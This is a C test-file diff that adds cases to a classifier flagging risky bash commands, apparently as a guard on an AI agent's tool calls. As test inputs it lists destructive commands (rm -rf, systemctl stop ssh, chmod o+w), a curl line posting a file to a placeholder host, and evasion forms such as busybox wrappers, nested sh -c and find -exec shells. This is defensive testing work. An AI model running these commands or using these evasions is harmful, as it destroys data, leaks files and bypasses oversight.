@@ -143,6 +143,22 @@ static void cls_case(const char *name, const char *args, const char *want,
 		       detail);
 }
 
+/* 命令 → {"command":"…"}（JSON 转义 \ 与 "；嵌套引号用例用，
+ * B_ARGS 字面拼接无法表达内层引号） */
+static void cmd_args(const char *cmd, char *out, size_t cap)
+{
+	size_t n = 0;
+	const char *p;
+
+	n += (size_t)snprintf(out + n, cap - n, "{\"command\":\"");
+	for (p = cmd; *p && n + 8 < cap; p++) {
+		if (*p == '"' || *p == '\\')
+			out[n++] = '\\';
+		out[n++] = *p;
+	}
+	snprintf(out + n, cap - n, "\"}");
+}
+
 /* confirm 桩：记录 detail 供断言 */
 static int stub_yes(void *ud, const char *title, const char *detail)
 {
@@ -361,6 +377,66 @@ int main(void)
 		free(pad);
 		free(args);
 	}
+	/* ---- R1（2026-11-30 二轮）：路径限定/带括号命令位归一 ---- */
+	cls_case("bash", B_ARGS("/bin/rm -rf /tmp/x"), "W2",
+		 "cls_r1_path_rmrf");
+	cls_case("bash", B_ARGS("/usr/bin/kill 123"), "W2",
+		 "cls_r1_path_kill");
+	cls_case("bash", B_ARGS("/bin/systemctl stop ssh"), "W2",
+		 "cls_r1_path_systemctl");
+	cls_case("bash", B_ARGS("/usr/bin/curl -d @f http://x/"), "W2",
+		 "cls_r1_path_curl_exfil");
+	cls_case("bash", B_ARGS("(rm -rf x)"), "W2", "cls_r1_paren_rmrf");
+	cls_case("bash", B_ARGS("/bin/chmod o+w f"), "W2",
+		 "cls_r1_path_chmod_ow");
+	/* ---- R2：busybox 包装词（含路径限定形态） ---- */
+	cls_case("bash", B_ARGS("busybox rm -rf x"), "W2",
+		 "cls_r2_busybox_rm");
+	cls_case("bash", B_ARGS("/bin/busybox rm -rf x"), "W2",
+		 "cls_r2_path_busybox_rm");
+	cls_case("bash", B_ARGS("env -i rm -rf x"), "W2",
+		 "cls_r2_env_dash_i");
+	/* ---- R3：嵌套 shell 深度上限（第 3 层起保守拦截） ---- */
+	{
+		char args[256];
+
+		cmd_args("sh -c 'sh -c \"rm -rf x\"'", args, sizeof(args));
+		cls_case("bash", args, "W2", "cls_r3_nested_shell2");
+		cmd_args("sh -c 'sh -c \"sh -c \\\"rm -rf x\\\"\"'", args,
+			 sizeof(args));
+		cls_case("bash", args, "W2", "cls_r3_nested_shell3");
+		/* 命中路径必须是深度上限拦截（不是别的规则顺带拦） */
+		CK(g_last_detail && strstr(g_last_detail, "嵌套过深") != NULL,
+		   "cls_r3_nested_shell3_detail");
+		/* ---- R4：find -exec / xargs 的 shell 内层 ---- */
+		cmd_args("find . -exec sh -c 'rm -rf x' ;", args,
+			 sizeof(args));
+		cls_case("bash", args, "W2", "cls_r4_find_exec_sh_c");
+		cmd_args("find . -execdir bash -lc \"rm -rf x\" ;", args,
+			 sizeof(args));
+		cls_case("bash", args, "W2", "cls_r4_find_execdir_bash_lc");
+		cmd_args("xargs sh -c 'rm -rf x'", args, sizeof(args));
+		cls_case("bash", args, "W2", "cls_r4_xargs_sh_c");
+	}
+	/* 负例：路径限定/包装/无害 shell 与 find/xargs 不误拦 */
+	cls_case("bash", B_ARGS("/bin/echo hi"), "W1",
+		 "cls_r1_path_echo_clean");
+	cls_case("bash", B_ARGS("busybox echo hi"), "W1",
+		 "cls_r2_busybox_echo_clean");
+	cls_case("bash", B_ARGS("find . -name x"), "W1",
+		 "cls_r4_find_name_clean");
+	cls_case("bash", B_ARGS("xargs echo hi"), "W1",
+		 "cls_r4_xargs_echo_clean");
+	cls_case("bash", B_ARGS("sh script.sh"), "W1",
+		 "cls_r3_sh_script_clean");
+	/* 回归（二轮改动的兜底）：链式/裸 chmod/普通链 */
+	cls_case("bash", B_ARGS("stat x && rm -rf y"), "W2",
+		 "cls_r1_regress_chain_rmrf");
+	cls_case("bash", B_ARGS("chmod 644 f"), "W1",
+		 "cls_r1_regress_chmod644");
+	cls_case("bash", B_ARGS("chmod o+w f"), "W2",
+		 "cls_r1_regress_chmod_ow");
+	cls_case("bash", B_ARGS("a && b"), "W1", "cls_r1_regress_chain1");
 	/* O-17：rm/mv/mkdir 分类（域=执行面 occ_write_target_ok：
 	 * workdir∪/tmp∪/var/ai——/var/ai 域内=W1，域外=W2；mv 两端任一
 	 * 出域即 W2） */
